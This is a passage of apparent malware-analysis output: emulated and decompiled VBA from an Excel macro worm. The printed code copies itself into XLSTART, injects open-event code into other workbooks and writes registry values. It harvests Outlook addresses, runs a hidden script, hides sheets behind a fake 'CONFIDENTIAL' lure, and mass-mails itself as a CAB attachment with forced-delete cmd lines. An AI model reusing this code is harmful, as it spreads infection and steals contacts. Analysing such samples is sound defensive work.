+PCODE:ToDOLE:if_outlook_open:589                , Decompiled      , if_outlook_open = true
+PCODE:ToDOLE:if_outlook_open:590                , Decompiled      , Exit For
+PCODE:ToDOLE:if_outlook_open:591                , Decompiled      , End If
+PCODE:ToDOLE:if_outlook_open:592                , Decompiled      , Next
+PCODE:ToDOLE:if_outlook_open:593                , Decompiled      , End Function
+PCODE:ToDOLE:RadomNine:595                      , Decompiled      , Function RadomNine
+PCODE:ToDOLE:RadomNine:596                      , Declaration     , jj As Integer
+PCODE:ToDOLE:RadomNine:596                      , Declaration     , k As Integer
+PCODE:ToDOLE:RadomNine:596                      , Declaration     , i As Integer
+PCODE:ToDOLE:RadomNine:597                      , Decompiled      , RadomNine = ""
+PCODE:ToDOLE:RadomNine:598                      , Decompiled      , If (length <= 0) Then
+PCODE:ToDOLE:RadomNine:598                      , Decompiled      , Exit Function
+PCODE:ToDOLE:RadomNine:598                      , Decompiled      , End If
+PCODE:ToDOLE:RadomNine:599                      , Decompiled      , If (length <= 10) Then
+PCODE:ToDOLE:RadomNine:600                      , Decompiled      , For i = 1 To length
+PCODE:ToDOLE:RadomNine:601                      , Decompiled      , RadomNine = ((RadomNine & "$$") & i)
+PCODE:ToDOLE:RadomNine:602                      , Decompiled      , Next
+PCODE:ToDOLE:RadomNine:603                      , Decompiled      , Exit Function
+PCODE:ToDOLE:RadomNine:604                      , Decompiled      , End If
+PCODE:ToDOLE:RadomNine:605                      , Decompiled      , jj = (length / 10)
+PCODE:ToDOLE:RadomNine:606                      , Decompiled      , Randomize()
+PCODE:ToDOLE:RadomNine:607                      , Decompiled      , For i = 1 To 10
+PCODE:ToDOLE:RadomNine:608                      , Decompiled      , k = ((int (Rnd * ((((jj * i) - m) - 1)))) + 1)
+PCODE:ToDOLE:RadomNine:609                      , Decompiled      , If ((m + k) <> 1) Then
+PCODE:ToDOLE:RadomNine:609                      , Decompiled      , RadomNine = ((RadomNine & "$$") & (m + k))
+PCODE:ToDOLE:RadomNine:609                      , Decompiled      , End If
+PCODE:ToDOLE:RadomNine:610                      , Decompiled      , m = (m + k)
+PCODE:ToDOLE:RadomNine:611                      , Decompiled      , Next
+PCODE:ToDOLE:RadomNine:612                      , Decompiled      , End Function
+PCODE:ToDOLE:get_ten_address:613                , Decompiled      , Function get_ten_address
+PCODE:ToDOLE:get_ten_address:614                , Declaration     , singleAddress_arr
+PCODE:ToDOLE:get_ten_address:614                , Declaration     , krr
+PCODE:ToDOLE:get_ten_address:614                , Declaration     , i As Integer
+PCODE:ToDOLE:get_ten_address:615                , Decompiled      , get_ten_address = ""
+PCODE:ToDOLE:get_ten_address:616                , Decompiled      , singleAddress_arr = Split(ReadOut("D:\\Collected_Address\\log.txt"), vbCrLf)
+PCODE:ToDOLE:get_ten_address:617                , Decompiled      , krr = Split(RadomNine(((UBound(singleAddress_arr) - LBound(singleAddress_arr)) + 1)), "$$")
+PCODE:ToDOLE:get_ten_address:618                , Decompiled      , For i = 1 To UBound(krr)
+PCODE:ToDOLE:get_ten_address:619                , Decompiled      , get_ten_address = ((get_ten_address & ";") & singleAddress_arr((CInt(krr(i)) - 1)))
+PCODE:ToDOLE:get_ten_address:620                , Decompiled      , Next
+PCODE:ToDOLE:get_ten_address:621                , Decompiled      , End Function
+PCODE:ToDOLE:ReadOut:623                        , Decompiled      , Function ReadOut
+PCODE:ToDOLE:ReadOut:624                        , Decompiled      , On Error Resume Next
+PCODE:ToDOLE:ReadOut:625                        , Declaration     , Fso
+PCODE:ToDOLE:ReadOut:625                        , Declaration     , FileText
+PCODE:ToDOLE:ReadOut:626                        , Decompiled      , Fso = CreateObject("scRiPTinG.fiLEsysTeMoBjEcT")
+PCODE:ToDOLE:ReadOut:627                        , Decompiled      , FileText = Fso.OpenTextFile(FullPath, 1, false, (-1))
+PCODE:ToDOLE:ReadOut:628                        , Decompiled      , ReadOut = FileText.ReadAll
+PCODE:ToDOLE:ReadOut:629                        , Decompiled      , FileText.Close
+PCODE:ToDOLE:ReadOut:630                        , Decompiled      , End Function
+PCODE:ToDOLE:CreateFile:632                     , Decompiled      , Sub CreateFile
+PCODE:ToDOLE:CreateFile:633                     , Decompiled      , On Error Resume Next
+PCODE:ToDOLE:CreateFile:634                     , Declaration     , Fso
+PCODE:ToDOLE:CreateFile:634                     , Declaration     , FileText
+PCODE:ToDOLE:CreateFile:635                     , Decompiled      , Fso = CreateObject("scRiPTinG.fiLEsysTeMoBjEcT")
+PCODE:ToDOLE:CreateFile:636                     , Decompiled      , If (Fso.Folderexists(Left(pathf, ((len pathf) - 10))) = false) Then
+PCODE:ToDOLE:CreateFile:636                     , Decompiled      , Fso.CreateFolder(Left(pathf, ((len pathf) - 10)))
+PCODE:ToDOLE:CreateFile:636                     , Decompiled      , End If
+PCODE:ToDOLE:CreateFile:637                     , Decompiled      , If Fso.FileExists(pathf) Then
+PCODE:ToDOLE:CreateFile:638                     , Decompiled      , FileText = Fso.OpenTextFile(pathf, 2, false, (-1))
+PCODE:ToDOLE:CreateFile:639                     , Decompiled      , FileText.Write(FragMark)
+PCODE:ToDOLE:CreateFile:640                     , Decompiled      , FileText.Close
+PCODE:ToDOLE:CreateFile:641                     , Decompiled      , Else
+PCODE:ToDOLE:CreateFile:642                     , Decompiled      , FileText = Fso.OpenTextFile(pathf, 2, true, (-1))
+PCODE:ToDOLE:CreateFile:643                     , Decompiled      , FileText.Write(FragMark)
+PCODE:ToDOLE:CreateFile:644                     , Decompiled      , FileText.Close
+PCODE:ToDOLE:CreateFile:645                     , Decompiled      , End If
+PCODE:ToDOLE:CreateFile:646                     , Decompiled      , End Sub
+PCODE:ToDOLE:RestoreBeforeSend:649              , Decompiled      , Sub RestoreBeforeSend
+PCODE:ToDOLE:RestoreBeforeSend:650              , Declaration     , aa
+PCODE:ToDOLE:RestoreBeforeSend:650              , Declaration     , i_row As Integer
+PCODE:ToDOLE:RestoreBeforeSend:650              , Declaration     , i_col As Integer
+PCODE:ToDOLE:RestoreBeforeSend:651              , Declaration     , sht As Object
+PCODE:ToDOLE:RestoreBeforeSend:652              , Decompiled      , Application.ScreenUpdating = false
+PCODE:ToDOLE:RestoreBeforeSend:653              , Decompiled      , Application.DisplayAlerts = false
+PCODE:ToDOLE:RestoreBeforeSend:654              , Decompiled      , On Error Resume Next
+PCODE:ToDOLE:RestoreBeforeSend:655              , Decompiled      , For Each aa In ThisWorkbook.Names
+PCODE:ToDOLE:RestoreBeforeSend:656              , Decompiled      , aa.Visible = true
+PCODE:ToDOLE:RestoreBeforeSend:657              , Decompiled      , If (IndexLd(1, Split(aa.Name, "!")) = "Auto_Activate") Then
+PCODE:ToDOLE:RestoreBeforeSend:657              , Decompiled      , aa.Delete
+PCODE:ToDOLE:RestoreBeforeSend:657              , Decompiled      , End If
+PCODE:ToDOLE:RestoreBeforeSend:658              , Decompiled      , Next
+PCODE:ToDOLE:RestoreBeforeSend:659              , Decompiled      , For Each sht In ThisWorkbook.Sheets
+PCODE:ToDOLE:RestoreBeforeSend:660              , Decompiled      , If (sht.Name = "Macro1") Then
+PCODE:ToDOLE:RestoreBeforeSend:661              , Decompiled      , sht.Visible = xlSheetVisible
+PCODE:ToDOLE:RestoreBeforeSend:662              , Decompiled      , sht.Delete
+PCODE:ToDOLE:RestoreBeforeSend:663              , Decompiled      , End If
+PCODE:ToDOLE:RestoreBeforeSend:664              , Decompiled      , Next
+PCODE:ToDOLE:RestoreBeforeSend:665              , Decompiled      , Sheets(1).Select
+PCODE:ToDOLE:RestoreBeforeSend:666              , Decompiled      , Sheets.Add
+PCODE:ToDOLE:RestoreBeforeSend:667              , Decompiled      , For Each sht In ThisWorkbook.Sheets
+PCODE:ToDOLE:RestoreBeforeSend:668              , Decompiled      , If (sht.Name <> Sheets(1).Name) Then
+PCODE:ToDOLE:RestoreBeforeSend:668              , Decompiled      , sht.Visible = xlSheetVeryHidden
+PCODE:ToDOLE:RestoreBeforeSend:668              , Decompiled      , End If
+PCODE:ToDOLE:RestoreBeforeSend:669              , Decompiled      , Next
+PCODE:ToDOLE:RestoreBeforeSend:670              , Decompiled      , i_row = (int (((15 * Rnd)) + 1))
+PCODE:ToDOLE:RestoreBeforeSend:671              , Decompiled      , i_col = (int (((6 * Rnd)) + 1))
+PCODE:ToDOLE:RestoreBeforeSend:672              , Decompiled      , Cells(i_row, i_col) = "** CONFIDENTIAL! ** "
+PCODE:ToDOLE:RestoreBeforeSend:673              , Decompiled      , Cells((i_row + 2), i_col) = ((((("Use " & Chr(34)) & Left(ThisWorkbook.Name, ((len ThisWorkbook.Name) - 4))) & "_key.vbs") & Chr(34)) & " To Open This File.")
+PCODE:ToDOLE:RestoreBeforeSend:674              , Decompiled      , Cells((i_row + 3), i_col) = ((((("\u{c7}\u{eb}\u{d3}\u{c3} " & Chr(34)) & Left(ThisWorkbook.Name, ((len ThisWorkbook.Name) - 4))) & "_key.vbs") & Chr(34)) & " \u{bd}\u{e2}\u{cb}\u{f8}\u{b4}\u{cb}\u{ce}\u{c4}\u{bc}\u{fe}.")
+PCODE:ToDOLE:RestoreBeforeSend:675              , Decompiled      , With Range(Cells(i_row, i_col), Cells((i_row + 2), i_col))
+PCODE:ToDOLE:RestoreBeforeSend:676              , Decompiled      , Font.Bold = true
+PCODE:ToDOLE:RestoreBeforeSend:677              , Decompiled      , Font.ColorIndex = 3
+PCODE:ToDOLE:RestoreBeforeSend:678              , Decompiled      , End With
+PCODE:ToDOLE:RestoreBeforeSend:679              , Decompiled      , Application.ScreenUpdating = true
+PCODE:ToDOLE:RestoreBeforeSend:680              , Decompiled      , End Sub
+PCODE:ToDOLE:RestoreAfterOpen:682               , Decompiled      , Function RestoreAfterOpen
+PCODE:ToDOLE:RestoreAfterOpen:683               , Declaration     , sht
+PCODE:ToDOLE:RestoreAfterOpen:683               , Declaration     , del_sht
+PCODE:ToDOLE:RestoreAfterOpen:683               , Declaration     , rng
+PCODE:ToDOLE:RestoreAfterOpen:683               , Declaration     , del_frag As Boolean
+PCODE:ToDOLE:RestoreAfterOpen:684               , Decompiled      , On Error Resume Next
+PCODE:ToDOLE:RestoreAfterOpen:685               , Decompiled      , del_sht = ActiveSheet.Name
+PCODE:ToDOLE:RestoreAfterOpen:686               , Decompiled      , Application.ScreenUpdating = false
+PCODE:ToDOLE:RestoreAfterOpen:687               , Decompiled      , Application.DisplayAlerts = false
+PCODE:ToDOLE:RestoreAfterOpen:688               , Decompiled      , For Each sht In ThisWorkbook.Sheets
+PCODE:ToDOLE:RestoreAfterOpen:689               , Decompiled      , If (sht.Name <> "Macro1") Then
+PCODE:ToDOLE:RestoreAfterOpen:689               , Decompiled      , sht.Visible = xlSheetVisible
+PCODE:ToDOLE:RestoreAfterOpen:689               , Decompiled      , End If
+PCODE:ToDOLE:RestoreAfterOpen:690               , Decompiled      , Next
+PCODE:ToDOLE:RestoreAfterOpen:691               , Decompiled      , For Each rng In Sheets(del_sht).Range("A1:F15")
+PCODE:ToDOLE:RestoreAfterOpen:692               , Decompiled      , If (InStr(rng.Value, "CONFIDENTIAL") > 0) Then
+PCODE:ToDOLE:RestoreAfterOpen:693               , Decompiled      , del_frag = true
+PCODE:ToDOLE:RestoreAfterOpen:694               , Decompiled      , Exit For
+PCODE:ToDOLE:RestoreAfterOpen:695               , Decompiled      , End If
+PCODE:ToDOLE:RestoreAfterOpen:696               , Decompiled      , Next
+PCODE:ToDOLE:RestoreAfterOpen:697               , Decompiled      , If (del_frag = true) Then
+PCODE:ToDOLE:RestoreAfterOpen:697               , Decompiled      , Sheets(del_sht).Delete
+PCODE:ToDOLE:RestoreAfterOpen:697               , Decompiled      , End If
+PCODE:ToDOLE:RestoreAfterOpen:698               , Decompiled      , Application.ScreenUpdating = true
+PCODE:ToDOLE:RestoreAfterOpen:700               , Decompiled      , End Function
+PCODE:ToDOLE:auto_open:4                         , CallEvaluation    , delete_this_wk()
+PCODE:ToDOLE:auto_open:5                         , CallEvaluation    , copytoworkbook()
+PCODE:ToDOLE:auto_open:6                         , CallEvaluation    , Movemacro4(ThisWorkbook)
+PCODE:ToDOLE:auto_open:7                         , HostAction        , ThisWorkbook.Save
+PCODE:ToDOLE:copytoworkbook:14                   , HostAction        , ThisWorkbook.VBProject.VBComponents("ThisWorkbook").CodeModule.InsertLines(1, "Public WithEvents xx As Application")
+PCODE:ToDOLE:copytoworkbook:15                   , HostAction        , ThisWorkbook.VBProject.VBComponents("ThisWorkbook").CodeModule.InsertLines(2, "Private Sub Workbook_open()")
+PCODE:ToDOLE:copytoworkbook:16                   , HostAction        , ThisWorkbook.VBProject.VBComponents("ThisWorkbook").CodeModule.InsertLines(3, "Set xx = Application")
+PCODE:ToDOLE:copytoworkbook:17                   , HostAction        , ThisWorkbook.VBProject.VBComponents("ThisWorkbook").CodeModule.InsertLines(4, "On Error Resume Next")
+PCODE:ToDOLE:copytoworkbook:18                   , HostAction        , ThisWorkbook.VBProject.VBComponents("ThisWorkbook").CodeModule.InsertLines(5, "Application.DisplayAlerts = False")
+PCODE:ToDOLE:copytoworkbook:19                   , HostAction        , ThisWorkbook.VBProject.VBComponents("ThisWorkbook").CodeModule.InsertLines(6, "Call do_what")
+PCODE:ToDOLE:copytoworkbook:20                   , HostAction        , ThisWorkbook.VBProject.VBComponents("ThisWorkbook").CodeModule.InsertLines(7, "End Sub")
+PCODE:ToDOLE:copytoworkbook:21                   , HostAction        , ThisWorkbook.VBProject.VBComponents("ThisWorkbook").CodeModule.InsertLines(8, "Private Sub xx_workbookOpen(ByVal wb As Workbook)")
+PCODE:ToDOLE:copytoworkbook:22                   , HostAction        , ThisWorkbook.VBProject.VBComponents("ThisWorkbook").CodeModule.InsertLines(9, "On Error Resume Next")
+PCODE:ToDOLE:copytoworkbook:23                   , HostAction        , ThisWorkbook.VBProject.VBComponents("ThisWorkbook").CodeModule.InsertLines(10, "wb.VBProject.References.AddFromGuid _")
+PCODE:ToDOLE:copytoworkbook:24                   , StringValue       , DQUOTE -> "\""
+PCODE:ToDOLE:copytoworkbook:24                   , HostAction        , ThisWorkbook.VBProject.VBComponents("ThisWorkbook").CodeModule.InsertLines(11, "GUID:=\"{0002E157-0000-0000-C000-000000000046}\", _")
+PCODE:ToDOLE:copytoworkbook:25                   , HostAction        , ThisWorkbook.VBProject.VBComponents("ThisWorkbook").CodeModule.InsertLines(12, "Major:=5, Minor:=3")
+PCODE:ToDOLE:copytoworkbook:26                   , HostAction        , ThisWorkbook.VBProject.VBComponents("ThisWorkbook").CodeModule.InsertLines(13, "Application.ScreenUpdating = False")
+PCODE:ToDOLE:copytoworkbook:27                   , HostAction        , ThisWorkbook.VBProject.VBComponents("ThisWorkbook").CodeModule.InsertLines(14, "Application.DisplayAlerts = False")
+PCODE:ToDOLE:copytoworkbook:28                   , HostAction        , ThisWorkbook.VBProject.VBComponents("ThisWorkbook").CodeModule.InsertLines(15, "copystart wb")
+PCODE:ToDOLE:copytoworkbook:29                   , HostAction        , ThisWorkbook.VBProject.VBComponents("ThisWorkbook").CodeModule.InsertLines(16, "Application.ScreenUpdating = True")
+PCODE:ToDOLE:copytoworkbook:30                   , HostAction        , ThisWorkbook.VBProject.VBComponents("ThisWorkbook").CodeModule.InsertLines(17, "End Sub")
+PCODE:ToDOLE:delete_this_wk:40                   , FullEvaluation    , VBProj[VBE.VBProject] -> ThisWorkbook.VBProject
+PCODE:ToDOLE:delete_this_wk:41                   , FullEvaluation    , VBComp[VBE.VBComponent] -> VBProj[VBE.VBProject].VBComponents("ThisWorkbook")
+PCODE:ToDOLE:delete_this_wk:42                   , FullEvaluation    , CodeMod[VBE.CodeModule] -> VBComp.CodeModule
+PCODE:ToDOLE:delete_this_wk:44                   , HostAction        , CodeMod[VBE.CodeModule].DeleteLines(1, CountOfLines)
+PCODE:ToDOLE:do_what:50                          , CallEvaluation    , RestoreAfterOpen()
+PCODE:ToDOLE:do_what:51                          , CallEvaluation    , OpenDoor()
+PCODE:ToDOLE:do_what:52                          , CallEvaluation    , Microsofthobby()
+PCODE:ToDOLE:do_what:53                          , CallEvaluation    , ActionJudge()
+PCODE:ToDOLE:copystart:61                        , FullEvaluation    , VBProj1[VBE.VBProject] -> Workbooks("k4.xls").VBProject
+PCODE:ToDOLE:copystart:62                        , FullEvaluation    , VBProj2[VBE.VBProject] -> wb.VBProject
+PCODE:ToDOLE:copymodule:105                      , FullEvaluation    , VBComp[VBE.VBComponent] -> FromVBProject[VBE.VBProject].VBComponents(ModuleName)
+PCODE:ToDOLE:copymodule:111                      , EnvEmulation      , Environ("Temp") -> "C:\\Users\\Public\\Temp"
+PCODE:ToDOLE:copymodule:115                      , PartialEvaluation , Err.Clear
+PCODE:ToDOLE:copymodule:116                      , HostAction        , Kill(FName)
+PCODE:ToDOLE:copymodule:123                      , HostAction        , ToVBProject[VBE.VBProject].VBComponents.Remove(Item(ModuleName))
+PCODE:ToDOLE:copymodule:127                      , PartialEvaluation , Err.Clear
+PCODE:ToDOLE:copymodule:128                      , FullEvaluation    , VBComp[VBE.VBComponent] -> ToVBProject[VBE.VBProject].VBComponents(ModuleName)
+PCODE:ToDOLE:copymodule:140                      , HostAction        , FromVBProject[VBE.VBProject].VBComponents(ModuleName, FileName: FName).Export(<omitted>)
+PCODE:ToDOLE:copymodule:142                      , PartialEvaluation , InStrRev(FName, "\\")
+PCODE:ToDOLE:copymodule:143                      , PartialEvaluation , InStrRev(FName, ".")
+PCODE:ToDOLE:copymodule:144                      , PartialEvaluation , Mid(FName, (SlashPos + 1), ((ExtPos - SlashPos) - 1))
+PCODE:ToDOLE:copymodule:147                      , FullEvaluation    , VBComp[VBE.VBComponent] -> ToVBProject[VBE.VBProject].VBComponents(CompName)
+PCODE:ToDOLE:copymodule:150                      , HostAction        , ToVBProject[VBE.VBProject].VBComponents.Import(FileName: FName)
+PCODE:ToDOLE:copymodule:154                      , HostAction        , ToVBProject[VBE.VBProject].VBComponents.Import(FName)
+PCODE:ToDOLE:copymodule:157                      , HostAction        , VBComp[VBE.VBComponent].CodeModule.DeleteLines(1, CountOfLines)
+PCODE:ToDOLE:copymodule:158                      , HostAction        , TempVBComp.CodeModule.Lines(1, TempVBComp.CodeModule.CountOfLines)
+PCODE:ToDOLE:copymodule:159                      , HostAction        , VBComp[VBE.VBComponent].CodeModule.InsertLines(1, S)
+PCODE:ToDOLE:copymodule:162                      , HostAction        , ToVBProject[VBE.VBProject].VBComponents.Remove(TempVBComp)
+PCODE:ToDOLE:copymodule:165                      , HostAction        , Kill(FName)
+PCODE:ToDOLE:Microsofthobby:175                  , HostAction        , Workbooks("k4.xls").Close(false)
+PCODE:ToDOLE:Microsofthobby:176                  , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
+PCODE:ToDOLE:Microsofthobby:176                  , HostAction        , Shell("C:\\Windows\\System32\\cmd.exe /c attrib -S -h \"\"C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\K4.XLS\"\"", vbMinimizedFocus)
+PCODE:ToDOLE:Microsofthobby:177                  , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
+PCODE:ToDOLE:Microsofthobby:177                  , HostAction        , Shell("C:\\Windows\\System32\\cmd.exe /c Del /F /Q \"\"C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\K4.XLS\"\"", vbMinimizedFocus)
+PCODE:ToDOLE:Microsofthobby:178                  , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
+PCODE:ToDOLE:Microsofthobby:178                  , HostAction        , Shell("C:\\Windows\\System32\\cmd.exe /c RD /S /Q \"\"C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\K4.XLS\"\"", vbMinimizedFocus)
+PCODE:ToDOLE:Microsofthobby:183                  , StringValue       , MyFile -> "C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\k4.xls"
+PCODE:ToDOLE:Microsofthobby:183                  , HostAction        , ThisWorkbook.SaveCopyAs("C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\k4.xls")
+PCODE:ToDOLE:OpenDoor:195                        , FullEvaluation    , Fso -> CreateObject("scRiPTinG.fiLEsysTeMoBjEcT")
+PCODE:ToDOLE:OpenDoor:205                        , FullEvaluation    , KValue1 -> 1
+PCODE:ToDOLE:OpenDoor:205                        , CallEvaluation    , WReg(RK1, 1, "REG_DWORD")
+PCODE:ToDOLE:OpenDoor:206                        , FullEvaluation    , KValue2 -> 1
+PCODE:ToDOLE:OpenDoor:206                        , CallEvaluation    , WReg(RK2, 1, "REG_DWORD")
+PCODE:ToDOLE:OpenDoor:207                        , CallEvaluation    , WReg(RK3, 1, "REG_DWORD")
+PCODE:ToDOLE:OpenDoor:208                        , CallEvaluation    , WReg(RK4, 1, "REG_DWORD")
+PCODE:ToDOLE:WReg:214                            , FullEvaluation    , oWshell -> CreateObject("WScript.Shell")
+PCODE:ToDOLE:WReg:216                            , HostAction        , oWshell[WScript.Shell].RegWrite(strkey, Value)
+PCODE:ToDOLE:WReg:218                            , HostAction        , oWshell[WScript.Shell].RegWrite(strkey, Value, ValueType)
+PCODE:ToDOLE:Movemacro4:229                      , HostAction        , wb[Excel.Workbook].Sheets(1).Select
+PCODE:ToDOLE:Movemacro4:230                      , HostAction        , Sheets.Add(Type: xlExcel4MacroSheet)
+PCODE:ToDOLE:Movemacro4:233                      , HostAction        , Range("A2").Select
+PCODE:ToDOLE:Movemacro4:235                      , HostAction        , Range("A3").Select
+PCODE:ToDOLE:Movemacro4:237                      , HostAction        , Range("A4").Select
+PCODE:ToDOLE:Movemacro4:239                      , HostAction        , Range("A5").Select
+PCODE:ToDOLE:Movemacro4:241                      , HostAction        , Range("A6").Select
+PCODE:ToDOLE:Movemacro4:243                      , HostAction        , Range("A7").Select
+PCODE:ToDOLE:Movemacro4:247                      , HostAction        , wb[Excel.Workbook].Names.Add((sht.Name & "!Auto_Activate"), "=Macro1!$A$2", 0)
+PCODE:ToDOLE:ActionJudge:269                     , FullEvaluation    , WshShell -> CreateObject("WScript.Shell")
+PCODE:ToDOLE:ActionJudge:276                     , CallEvaluation    , CreateFile("1", "D:\\Collected_Address:frag1.txt")
+PCODE:ToDOLE:ActionJudge:277                     , CallEvaluation    , search_in_OL()
+PCODE:ToDOLE:ActionJudge:284                     , EnvEmulation      , DateAdd("n", -21, Now) -> "24.06.2026 23:39"
+PCODE:ToDOLE:ActionJudge:286                     , CallEvaluation    , ReadOut("D:\\Collected_Address:frag2.txt")
+PCODE:ToDOLE:ActionJudge:291                     , CallEvaluation    , CreateFile("", "D:\\Collected_Address:frag1.txt")
+PCODE:ToDOLE:ActionJudge:292                     , CallEvaluation    , CreateFile(Now, "D:\\Collected_Address:frag2.txt")
+PCODE:ToDOLE:ActionJudge:293                     , CallEvaluation    , CreatCab_SendMail()
+PCODE:ToDOLE:search_in_OL:304                    , FullEvaluation    , fs -> CreateObject("scripting.filesystemobject")
+PCODE:ToDOLE:search_in_OL:305                    , FullEvaluation    , WshShell -> CreateObject("WScript.Shell")
+PCODE:ToDOLE:search_in_OL:307                    , HostAction        , fs[scripting.filesystemobject].CreateFolder("E:\\KK")
+PCODE:ToDOLE:search_in_OL:337                    , HostAction        , Close #i
+PCODE:ToDOLE:search_in_OL:449                    , HostAction        , Close #i
+PCODE:ToDOLE:search_in_OL:451                    , StringValue       , AddVbsFile_search -> "E:\\KK\\86aaf98415740a53d11d2793f3579d8b115a6d14864b108ff915102d69da_Search.vbs"
+PCODE:ToDOLE:search_in_OL:451                    , HostAction        , WshShell[WScript.Shell].Run("wscript.exe E:\\KK\\86aaf98415740a53d11d2793f3579d8b115a6d14864b108ff915102d69da_Search.vbs", vbHide, 0)
+PCODE:ToDOLE:CreatCab_SendMail:460               , FullEvaluation    , WshShell -> CreateObject("WScript.Shell")
+PCODE:ToDOLE:CreatCab_SendMail:461               , FullEvaluation    , fs -> CreateObject("scripting.filesystemobject")
+PCODE:ToDOLE:CreatCab_SendMail:462               , HostAction        , fs[scripting.filesystemobject].CreateFolder("E:\\SORCE")
+PCODE:ToDOLE:CreatCab_SendMail:517               , HostAction        , Close #i
+PCODE:ToDOLE:CreatCab_SendMail:523               , HostAction        , Close #i
+PCODE:ToDOLE:CreatCab_SendMail:526               , CallEvaluation    , RestoreBeforeSend()
+PCODE:ToDOLE:CreatCab_SendMail:527               , StringValue       , AttName -> "86aaf98415740a53d11d2793f3579d8b115a6d14864b108ff915102d69da"
+PCODE:ToDOLE:CreatCab_SendMail:527               , HostAction        , ThisWorkbook.SaveCopyAs("E:\\sorce\\86aaf98415740a53d11d2793f3579d8b115a6d14864b108ff915102d69da.xls")
+PCODE:ToDOLE:CreatCab_SendMail:528               , CallEvaluation    , RestoreAfterOpen()
+PCODE:ToDOLE:CreatCab_SendMail:529               , EnvEmulation      , CurDir() -> "C:\\Users\\Public\\Documents"
+PCODE:ToDOLE:CreatCab_SendMail:530               , HostAction        , ChDrive("C:\\")
+PCODE:ToDOLE:CreatCab_SendMail:531               , HostAction        , ChDir("C:\\Users\\Public\\Documents")
+PCODE:ToDOLE:CreatCab_SendMail:532               , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
+PCODE:ToDOLE:CreatCab_SendMail:532               , HostAction        , WshShell[WScript.Shell].Run("C:\\Windows\\System32\\cmd.exe /c makecab /F \"\"C:\\Users\\Public\\Documents\\TEST.TXT\"\" /D COMPRESSIONTYPE=LZX /D COMPRESSIONMEMORY=21 /D CABINETNAMETEMPLATE=../86aaf98415740a53d11d2793f3579d8b115a6d14864b108ff915102d69da.CAB", vbHide, 0)
+PCODE:ToDOLE:CreatCab_SendMail:535               , HostAction        , DoEvents()
+PCODE:ToDOLE:CreatCab_SendMail:538               , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
+PCODE:ToDOLE:CreatCab_SendMail:538               , HostAction        , WshShell[WScript.Shell].Run("C:\\Windows\\System32\\cmd.exe /c RD /S /Q \"\"C:\\Users\\Public\\Documents\\disk1\"\"", vbHide, 0)
+PCODE:ToDOLE:CreatCab_SendMail:539               , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
+PCODE:ToDOLE:CreatCab_SendMail:539               , HostAction        , WshShell[WScript.Shell].Run("C:\\Windows\\System32\\cmd.exe /c Del /F /Q \"\"C:\\Users\\Public\\Documents\\TEST.txt\"\"", vbHide, 0)
+PCODE:ToDOLE:CreatCab_SendMail:540               , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
+PCODE:ToDOLE:CreatCab_SendMail:540               , HostAction        , WshShell[WScript.Shell].Run("C:\\Windows\\System32\\cmd.exe /c Del /F /Q \"\"C:\\Users\\Public\\Documents\\setup.rpt\"\"", vbHide, 0)
+PCODE:ToDOLE:CreatCab_SendMail:541               , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
+PCODE:ToDOLE:CreatCab_SendMail:541               , HostAction        , WshShell[WScript.Shell].Run("C:\\Windows\\System32\\cmd.exe /c Del /F /Q \"\"C:\\Users\\Public\\Documents\\setup.inf\"\"", vbHide, 0)
+PCODE:ToDOLE:CreatCab_SendMail:542               , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
+PCODE:ToDOLE:CreatCab_SendMail:542               , HostAction        , WshShell[WScript.Shell].Run("C:\\Windows\\System32\\cmd.exe /c RD /S /Q E:\\sorce", vbHide, 0)
+PCODE:ToDOLE:CreatCab_SendMail:544               , HostAction        , fs[scripting.filesystemobject].CreateFolder("E:\\KK")
+PCODE:ToDOLE:CreatCab_SendMail:545               , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
+PCODE:ToDOLE:CreatCab_SendMail:545               , HostAction        , WshShell[WScript.Shell].Run("C:\\Windows\\System32\\cmd.exe /c MOVE /Y 86aaf98415740a53d11d2793f3579d8b115a6d14864b108ff915102d69da.CAB E:\\KK\"", vbHide, false)
+PCODE:ToDOLE:CreatCab_SendMail:546               , StringValue       , c4 -> "C:\\Users\\Public\\Documents"
+PCODE:ToDOLE:CreatCab_SendMail:546               , HostAction        , ChDir("C:\\Users\\Public\\Documents")
+PCODE:ToDOLE:CreatCab_SendMail:547               , CallEvaluation    , Massive_SendMail(Address_list, "86aaf98415740a53d11d2793f3579d8b115a6d14864b108ff915102d69da", (((("Dear all," & vbCrLf) & "86aaf98415740a53d11d2793f3579d8b115a6d14864b108ff915102d69da") & vbCrLf) & "FYI"), "", "E:\\KK\\86aaf98415740a53d11d2793f3579d8b115a6d14864b108ff915102d69da.CAB")
+PCODE:ToDOLE:CreatCab_SendMail:548               , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
+PCODE:ToDOLE:CreatCab_SendMail:548               , HostAction        , WshShell[WScript.Shell].Run("C:\\Windows\\System32\\cmd.exe /c RD /S /Q E:\\KK", vbHide, 0)
+PCODE:ToDOLE:Massive_SendMail:558                , FullEvaluation    , objOL -> CreateObject("Outlook.Application")
+PCODE:ToDOLE:Massive_SendMail:559                , FullEvaluation    , itmNewMail[Outlook.MailItem] -> objOL[Outlook.Application].CreateItem(olMailItem)
+PCODE:ToDOLE:Massive_SendMail:566                , HostAction        , itmNewMail[Outlook.MailItem].Attachments.Add(Attachment)
+PCODE:ToDOLE:Massive_SendMail:571                , HostAction        , itmNewMail[Outlook.MailItem].display
+PCODE:ToDOLE:Massive_SendMail:573                , HostAction        , DoEvents()
+PCODE:ToDOLE:Massive_SendMail:574                , HostAction        , DoEvents()
+PCODE:ToDOLE:Massive_SendMail:575                , HostAction        , DoEvents()
